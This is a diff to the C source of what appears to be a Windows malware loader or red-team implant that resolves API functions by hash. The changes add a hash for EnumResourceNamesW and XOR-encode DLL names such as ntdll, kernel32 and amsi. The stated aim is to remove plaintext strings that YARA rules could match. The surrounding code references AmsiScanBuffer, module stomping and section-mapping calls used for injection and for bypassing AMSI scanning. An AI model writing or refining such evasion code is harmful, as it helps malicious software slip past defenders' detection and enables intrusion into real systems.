@@ -244,6 +244,7 @@ extern "C" {
     DWORD g_Hash_GetConsoleWindow        = 0;
     DWORD g_Hash_ShowWindow              = 0;
     DWORD g_Hash_SetStdHandle            = 0;
+    DWORD g_Hash_EnumResourceNamesW      = 0;
     DWORD g_Hash_amsi                    = 0;   /* module — wide-char hash, set at runtime */
     DWORD g_Hash_AmsiScanBuffer          = 0;
     DWORD g_Hash_SetProcessMitigationPolicy = 0;
@@ -292,16 +293,40 @@ CTIME_HASHA(AllocConsole)              // AllocConsole_Rotr32A
 CTIME_HASHA(GetConsoleWindow)          // GetConsoleWindow_Rotr32A
 CTIME_HASHA(ShowWindow)                // ShowWindow_Rotr32A
 CTIME_HASHA(SetStdHandle)              // SetStdHandle_Rotr32A
+CTIME_HASHA(EnumResourceNamesW)        // EnumResourceNamesW_Rotr32A
 CTIME_HASHA(AmsiScanBuffer)            // AmsiScanBuffer_Rotr32A
 CTIME_HASHA(SetProcessMitigationPolicy) // SetProcessMitigationPolicy_Rotr32A
+
+/* =========================================================================
+ *  Module names — XOR-encoded (key 0x5A, same convention as the k_dll_* pool
+ *  in ModuleStomping.c).  Wide literals such as L"ntdll.dll" land in .rdata
+ *  byte-identical in every build, which is a YARA anchor; the tables below
+ *  decode to the same text on the stack and hash to the same values.
+ * ========================================================================= */
+#define MODNAME_XOR_KEY 0x5Au
+
+static const BYTE k_name_ntdll[]      = {0x34,0x2E,0x3E,0x36,0x36,0x74,0x3E,0x36,0x36};                         /* ntdll.dll      */
+static const BYTE k_name_kernel32[]   = {0x31,0x3F,0x28,0x34,0x3F,0x36,0x69,0x68,0x74,0x3E,0x36,0x36};               /* kernel32.dll   */
+static const BYTE k_name_kernelbase[] = {0x31,0x3F,0x28,0x34,0x3F,0x36,0x38,0x3B,0x29,0x3F,0x74,0x3E,0x36,0x36};     /* kernelbase.dll */
+static const BYTE k_name_user32[]     = {0x2F,0x29,0x3F,0x28,0x69,0x68,0x74,0x3E,0x36,0x36};                        /* user32.dll     */
+static const BYTE k_name_advapi32[]   = {0x3B,0x3E,0x2C,0x3B,0x2A,0x33,0x69,0x68,0x74,0x3E,0x36,0x36};               /* advapi32.dll   */
+static const BYTE k_name_amsi[]       = {0x3B,0x37,0x29,0x33,0x74,0x3E,0x36,0x36};                                  /* amsi.dll       */
+
+static DWORD HashModuleNameEnc(const BYTE* enc, int len) {
+    wchar_t name[32]; /* longest entry is 14 chars */
+    for (int i = 0; i < len; i++) name[i] = (wchar_t)(enc[i] ^ MODNAME_XOR_KEY);
+    name[len] = L'\0';
+    return HashStringDjb2W(name);
+}
+
 void ApiHashing_InitHashes(void) {
     /* Module names use the wide-char hasher — must match GetModuleHandleH's
      * PEB LDR walk which hashes BaseDllName (a UNICODE_STRING). */
-    g_Hash_ntdll = HashStringDjb2W(L"ntdll.dll");
-    g_Hash_kernel32 = HashStringDjb2W(L"kernel32.dll");
-	g_Hash_kernelbase = HashStringDjb2W(L"kernelbase.dll");
-    g_Hash_user32 = HashStringDjb2W(L"user32.dll");
-    g_Hash_advapi32 = HashStringDjb2W(L"advapi32.dll");
+    g_Hash_ntdll = HashModuleNameEnc(k_name_ntdll, (int)sizeof(k_name_ntdll));
+    g_Hash_kernel32 = HashModuleNameEnc(k_name_kernel32, (int)sizeof(k_name_kernel32));
+	g_Hash_kernelbase = HashModuleNameEnc(k_name_kernelbase, (int)sizeof(k_name_kernelbase));
+    g_Hash_user32 = HashModuleNameEnc(k_name_user32, (int)sizeof(k_name_user32));
+    g_Hash_advapi32 = HashModuleNameEnc(k_name_advapi32, (int)sizeof(k_name_advapi32));
     g_Hash_ZwCreateSection = ZwCreateSection_Rotr32A;
     g_Hash_ZwMapViewOfSection = ZwMapViewOfSection_Rotr32A;
     g_Hash_ZwUnmapViewOfSection = ZwUnmapViewOfSection_Rotr32A;
@@ -345,7 +370,8 @@ void ApiHashing_InitHashes(void) {
     g_Hash_GetConsoleWindow        = GetConsoleWindow_Rotr32A;
     g_Hash_ShowWindow              = ShowWindow_Rotr32A;
     g_Hash_SetStdHandle            = SetStdHandle_Rotr32A;
-    g_Hash_amsi                    = HashStringDjb2W(L"amsi.dll");
+    g_Hash_EnumResourceNamesW      = EnumResourceNamesW_Rotr32A;
+    g_Hash_amsi                    = HashModuleNameEnc(k_name_amsi, (int)sizeof(k_name_amsi));
     g_Hash_AmsiScanBuffer          = AmsiScanBuffer_Rotr32A;
     g_Hash_SetProcessMitigationPolicy = SetProcessMitigationPolicy_Rotr32A;
 }
